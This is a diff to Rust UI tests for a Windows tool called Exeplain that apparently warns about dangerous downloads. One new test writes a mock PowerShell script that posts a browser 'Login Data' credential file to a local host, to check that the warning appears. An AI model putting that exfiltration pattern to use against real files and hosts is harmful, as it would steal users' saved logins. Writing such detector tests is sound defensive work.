@@ -4,26 +4,21 @@ use std::{
     env, fs,
     path::{Path, PathBuf},
     process::{Child, Command},
+    sync::Mutex,
     thread,
-    time::{Duration, Instant},
+    time::{Duration, Instant, SystemTime},
 };
 
 use windows::{
     Win32::{
-        Foundation::{HWND, POINT, RECT},
+        Foundation::{HWND, LPARAM, POINT, RECT, WPARAM},
         Graphics::Gdi::{
             BI_RGB, BITMAPINFO, BITMAPINFOHEADER, BitBlt, CAPTUREBLT, CreateCompatibleBitmap,
             CreateCompatibleDC, DIB_RGB_COLORS, DeleteDC, DeleteObject, GetDC, GetDIBits,
             ReleaseDC, SRCCOPY, SelectObject,
         },
         System::Com::{
-            CLSCTX_ALL, CLSCTX_INPROC_SERVER, COINIT_MULTITHREADED, CoCreateInstance,
-            CoInitializeEx, IServiceProvider,
-        },
-        System::Variant::VARIANT,
-        UI::Shell::{
-            IFolderView2, IShellBrowser, IShellWindows, IWebBrowserApp, SID_STopLevelBrowser,
-            ShellWindows,
+            CLSCTX_INPROC_SERVER, COINIT_MULTITHREADED, CoCreateInstance, CoInitializeEx,
         },
         UI::{
             Accessibility::{
@@ -36,15 +31,17 @@ use windows::{
                 SendInput,
             },
             WindowsAndMessaging::{
-                FindWindowExW, FindWindowW, GA_ROOT, GetAncestor, GetClassNameW, GetCursorPos,
+                FindWindowW, GA_ROOT, GetAncestor, GetClassNameW, GetCursorPos,
                 GetForegroundWindow, GetSystemMetrics, GetWindowRect, GetWindowTextW,
                 IsWindowVisible, PostMessageW, SM_CXSCREEN, SM_CYSCREEN, SetCursorPos,
-                SetForegroundWindow, WM_CLOSE, WindowFromPoint,
+                SetForegroundWindow, WM_CLOSE, WM_USER, WindowFromPoint,
             },
         },
     },
-    core::{Interface, w},
+    core::w,
 };
+
+static MOUSE: Mutex<()> = Mutex::new(());
 
 struct Stage {
     app: Child,
@@ -110,33 +107,6 @@ fn describe() {
             );
         }
         println!("pointer: {pointer:?}, popup: {:?}", popup());
-        let windows: IShellWindows = CoCreateInstance(&ShellWindows, None, CLSCTX_ALL).unwrap();
-        println!("front windows: {:?}", windows.Count());
-        for index in 0..windows.Count().unwrap_or(0) {
-            let Ok(entry) = windows.Item(&VARIANT::from(index)) else {
-                continue;
-            };
-            let app: IWebBrowserApp = entry.cast().unwrap();
-            let tab = FindWindowExW(
-                Some(GetForegroundWindow()),
-                None,
-                w!("ShellTabWindowClass"),
-                None,
-            );
-            println!("front window {index}: {:?}, tab {tab:?}", app.HWND());
-            for service in [SID_STopLevelBrowser, IShellBrowser::IID] {
-                let browser = app
-                    .cast::<IServiceProvider>()
-                    .and_then(|provider| provider.QueryService::<IShellBrowser>(&service));
-                let window = browser.as_ref().map(|browser| browser.GetWindow());
-                let view = browser.as_ref().map(|browser| {
-                    browser
-                        .QueryActiveShellView()
-                        .and_then(|view| view.cast::<IFolderView2>())
-                });
-                println!("front browser: {window:?}, view {view:?}");
-            }
-        }
     }
 }
 
@@ -305,6 +275,7 @@ fn click() {
 #[test]
 #[ignore = "moves the mouse and opens File Explorer"]
 fn answers_beside_the_file() {
+    let _mouse = MOUSE.lock();
     let stage = Stage::open();
 
     stage.point_at(0);
@@ -344,4 +315,60 @@ fn answers_beside_the_file() {
 
     unsafe { SetCursorPos(2, 2).unwrap() };
     wait("the popup to close", || popup().is_none().then_some(()));
+}
+
+fn warning() -> Option<HWND> {
+    unsafe {
+        FindWindowW(w!("#32770"), w!("Exeplain"))
+            .ok()
+            .filter(|window| IsWindowVisible(*window).as_bool())
+    }
+}
+
+fn choose(window: HWND, button: usize) {
+    const TDM_CLICK_BUTTON: u32 = WM_USER + 102;
+    unsafe { PostMessageW(Some(window), TDM_CLICK_BUTTON, WPARAM(button), LPARAM(0)).unwrap() };
+    wait("the warning to close", || warning().is_none().then_some(()));
+}
+
+#[test]
+#[ignore = "writes to the Downloads folder"]
+fn warns_about_a_dangerous_download() {
+    let _mouse = MOUSE.lock();
+    let mut app = Command::new(env!("CARGO_BIN_EXE_exeplain"))
+        .spawn()
+        .unwrap();
+    wait("Exeplain to start", || unsafe {
+        FindWindowW(w!("ExeplainPopup"), None).ok()
+    });
+    thread::sleep(Duration::from_secs(1));
+    let downloads = PathBuf::from(env::var_os("USERPROFILE").unwrap()).join("Downloads");
+    fs::create_dir_all(&downloads).unwrap();
+    let file = downloads.join("exeplain-test.ps1");
+    let now = SystemTime::UNIX_EPOCH.elapsed().unwrap().as_nanos();
+    let source = |mark: &str| {
+        format!(
+            "$f = 'C:\\nowhere\\{mark}{now}\\Login Data'\r\nInvoke-RestMethod http://localhost:9 -Method Post -InFile $f\r\n"
+        )
+    };
+
+    fs::write(&file, source("a")).unwrap();
+    let window = wait("a warning", warning);
+    thread::sleep(Duration::from_millis(700));
+    picture("danger");
+    choose(window, 101);
+    assert!(file.exists());
+
+    fs::remove_file(&file).unwrap();
+    fs::write(&file, source("a")).unwrap();
+    thread::sleep(Duration::from_secs(4));
+    assert!(warning().is_none(), "it warned twice about a kept file");
+
+    fs::remove_file(&file).unwrap();
+    fs::write(&file, source("b")).unwrap();
+    choose(wait("a second warning", warning), 100);
+    wait("the file to be deleted", || (!file.exists()).then_some(()));
+
+    app.kill().unwrap();
+    app.wait().unwrap();
 }
